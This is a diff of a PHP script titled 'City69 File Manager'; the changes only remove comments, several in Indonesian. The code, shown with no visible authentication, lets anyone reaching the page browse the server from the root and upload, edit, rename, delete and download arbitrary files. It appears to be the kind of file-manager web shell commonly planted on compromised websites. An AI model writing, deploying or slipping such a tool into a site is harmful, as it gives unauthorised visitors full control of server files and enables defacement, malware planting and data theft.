@@ -1,11 +1,7 @@
 <?php
 error_reporting(E_ALL);
 session_start();
-
-// Simpan direktori tempat script ini berada (PHP 4 compatible)
 $SCRIPT_DIR = rtrim(realpath(dirname(__FILE__)), '/');
-
-// Gunakan DOCUMENT_ROOT sebagai base path
 $ROOT = rtrim(realpath($_SERVER['DOCUMENT_ROOT']), '/');
 
 function safe_path($path)
@@ -18,8 +14,6 @@ function safe_path($path)
     
     return $real;
 }
-
-// Fungsi alternatif untuk file_put_contents (PHP 4 compatible)
 if (!function_exists('file_put_contents')) {
     function file_put_contents($filename, $data) {
         $fp = @fopen($filename, 'w');
@@ -29,8 +23,6 @@ if (!function_exists('file_put_contents')) {
         return $bytes;
     }
 }
-
-// Fungsi alternatif untuk scandir (PHP 4 compatible)
 if (!function_exists('scandir')) {
     function scandir($dir) {
         $dh = @opendir($dir);
@@ -44,17 +36,12 @@ if (!function_exists('scandir')) {
         return $files;
     }
 }
-
-// Mendapatkan directory yang diminta
 $requested_dir = isset($_GET['dir']) ? $_GET['dir'] : $SCRIPT_DIR;
-
-// Coba akses directory yang diminta
 $current = safe_path($requested_dir);
 $path_error = false;
 $error_message = '';
 
 if (!$current) {
-    // Jika gagal, tetap di directory sebelumnya atau script directory
     if (isset($_SESSION['last_valid_dir'])) {
         $current = $_SESSION['last_valid_dir'];
     } else {
@@ -63,13 +50,10 @@ if (!$current) {
     $path_error = true;
     $error_message = "Cannot Access Directory: " . htmlspecialchars($requested_dir);
 } else {
-    // Simpan directory yang valid ke session
     $_SESSION['last_valid_dir'] = $current;
 }
 
 $msg = '';
-
-/* UPLOAD */
 if (isset($_POST['upload'])) {
     if (!empty($_FILES['file']['name'])) {
         $dest = $current . '/' . basename($_FILES['file']['name']);
@@ -80,8 +64,6 @@ if (isset($_POST['upload'])) {
         }
     }
 }
-
-/* NEW FILE */
 if (isset($_POST['new_file'])) {
     $name = trim($_POST['filename']);
 
@@ -94,8 +76,6 @@ if (isset($_POST['new_file'])) {
         }
     }
 }
-
-/* NEW FOLDER */
 if (isset($_POST['new_folder'])) {
     $name = trim($_POST['foldername']);
 
@@ -109,7 +89,6 @@ if (isset($_POST['new_folder'])) {
     }
 }
 
-/* DELETE */
 if (isset($_GET['delete'])) {
 
     $target = safe_path($_GET['delete']);
@@ -134,7 +113,6 @@ if (isset($_GET['delete'])) {
     }
 }
 
-/* RENAME */
 if (isset($_POST['rename'])) {
 
     $old = safe_path($_POST['old']);
@@ -150,8 +128,6 @@ if (isset($_POST['rename'])) {
         }
     }
 }
-
-/* SAVE FILE - Redirect back to the same directory after save */
 if (isset($_POST['save_file'])) {
 
     $file = safe_path($_POST['file']);
@@ -159,20 +135,15 @@ if (isset($_POST['save_file'])) {
     if ($file && is_file($file)) {
 
         if (file_put_contents($file, $_POST['content']) !== false) {
-            // Set success message in session
             $_SESSION['save_msg'] = "File saved successfully";
         } else {
             $_SESSION['save_msg'] = "Failed to save file";
         }
     }
-    
-    // Redirect back to the directory where the file is located (not home)
     $redirect_dir = dirname($file);
     header("Location: ?dir=" . urlencode($redirect_dir));
     exit;
 }
-
-/* DOWNLOAD */
 if (isset($_GET['download'])) {
 
     $file = safe_path($_GET['download']);
@@ -190,14 +161,11 @@ if (isset($_GET['download'])) {
         exit;
     }
 }
-
-// Check for saved message from session
 if (isset($_SESSION['save_msg'])) {
     $msg = $_SESSION['save_msg'];
     unset($_SESSION['save_msg']);
 }
 
-/* EDIT */
 if (isset($_GET['edit'])) {
 
     $file = safe_path($_GET['edit']);
@@ -278,8 +246,6 @@ if (isset($_GET['edit'])) {
         exit;
     }
 }
-
-// Hanya scandir jika path valid dan bisa diakses
 $sortedItems = array();
 $directories = array();
 $files = array();
@@ -310,13 +276,9 @@ if (!$path_error && $current) {
         $sortedItems = array_merge($directories, $files);
     }
 }
-
-// Breadcrumb
 $path = $current;
 $path = str_replace("\\", "/", $path);
 $paths = explode("/", $path);
-
-// Filter empty values from paths (PHP 4 compatible)
 $filtered_paths = array();
 foreach ($paths as $p) {
     if ($p !== '') {
@@ -333,7 +295,6 @@ $paths = $filtered_paths;
 <title>City69 File Manager</title>
 
 <style>
-/* DARK THEME - PHP 4 Compatible */
 body{
     font-family: Arial, sans-serif;
     margin: 20px;
@@ -499,13 +460,9 @@ button:hover {
     padding: 40px;
     color: #718096;
 }
-
-/* Input placeholder color */
 ::placeholder {
     color: #718096;
 }
-
-/* Scrollbar styling */
 ::-webkit-scrollbar {
     width: 8px;
     height: 8px;
@@ -536,8 +493,6 @@ button:hover {
     <?php echo $error_message; ?>
 </div>
 <?php endif; ?>
-
-<!-- Action Bar -->
 <div class="action-bar">
     <form method="post" enctype="multipart/form-data" class="action-group">
         <input type="file" name="file">
@@ -558,8 +513,6 @@ button:hover {
 <div>
     <a href="?dir=<?php echo urlencode($SCRIPT_DIR); ?>" class="home-link">Home</a>
 </div>
-
-<!-- Breadcrumb -->
 <div class="breadcrumb">
     <strong>Current Directory:</strong><br>
     <a href="?dir=/">/</a>
@@ -572,13 +525,9 @@ button:hover {
     }
     ?>
 </div>
-
 <br>
-
 <h3>Directory Contents</h3>
-
 <?php if($path_error): ?>
-    <!-- TIDAK MENAMPILKAN TABEL SAMA SEKALI -->
 <?php elseif(empty($sortedItems)): ?>
     <div class="empty-message">Directory is empty</div>
 <?php else: ?>
